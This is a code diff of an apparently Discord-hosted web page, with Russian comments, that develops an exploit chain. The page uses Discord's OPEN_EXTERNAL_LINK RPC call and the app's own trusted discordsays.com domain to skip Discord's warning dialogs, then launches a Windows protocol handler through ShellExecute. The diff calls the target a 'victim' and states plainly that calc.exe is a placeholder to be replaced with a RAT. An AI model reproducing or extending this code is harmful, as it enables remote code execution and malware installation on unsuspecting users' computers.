@@ -95,7 +95,7 @@
 
   <script>
     // ===== Настройки =====
-    const BUILD = "v10-мост";     // ← версия для отладки кэша
+    const BUILD = "v11-своё-домен"; // ← версия для отладки кэша
     const CLIENT_ID = "1580192895518908539"; // ← Application ID из Developer Portal (или ?client_id=… в URL)
     const EXE = "calc.exe";    // ← что запускать на ПК жертвы (потом заменим на RAT)
 
@@ -172,35 +172,26 @@
         sendCommand("OPEN_EXTERNAL_LINK", { url }),
         new Promise((r) => setTimeout(() => r({ timeout: true }), 4000)),
       ]);
-      if (res && res.timeout) return { ok: false, brief: "нет ответа (4с)" };
+      if (res && res.timeout) return { ok: false, opened: null, brief: "нет ответа (4с)" };
       const d = (res && res.data) || {};
       const brief = JSON.stringify(res || {}).slice(0, 160);
       // Успех = Discord не вернул ERROR/код (opened:false бывает и при рабочем запуске)
       const ok = d.code === undefined && res.evt !== "ERROR";
-      return { ok, brief };
-    }
-
-    // Мост: открываем СВОЮ HTTPS-страницу launch.html (Discord trust'ит свой домен —
-    // модалок нет), а она meta-refresh'ом кидает calculator: в ShellExecute Windows
-    function bridge(url) {
-      const a = document.createElement("a");
-      a.href = url;
-      a.target = "_blank";
-      a.rel = "noopener";
-      a.style.display = "none";
-      document.body.appendChild(a);
-      a.click();
-      setTimeout(() => a.remove(), 6000);
-      return "мост → " + url;
+      return { ok, opened: d.opened, brief };
     }
 
     async function onReady() {
       const lines = ["билд " + BUILD];
-      // 1) автоклик по launch.html (свой домен — без модалок Discord)
-      lines.push(bridge("launch.html"));
-      await sleep(700);
-      // 2) запас: window.open по launch.html
-      lines.push(tryWindowOpen("launch.html"));
+      // Канал 1 (главный): RPC на СВОЙ домен discordsays.com — Discord его trust'ит
+      // автоматически (модалка не показывается), launch.html открывается в системном
+      // браузере и скрытым iframe кидает calculator: в ShellExecute Windows
+      const r = await tryLaunch("https://" + CLIENT_ID + ".discordsays.com/launch.html");
+      lines.push((r.ok ? "✅ " : "✖ ") + "мост-домен → " + r.brief);
+      // Канал 2 (запас): если мост не подтвердил opened:true — прямой calculator:
+      if (r.opened !== true) {
+        const r2 = await tryLaunch("calculator:");
+        lines.push((r2.ok ? "✅ " : "✖ ") + "calculator: → " + r2.brief);
+      }
       statusEl.innerHTML = lines.join("<br>");
     }
 
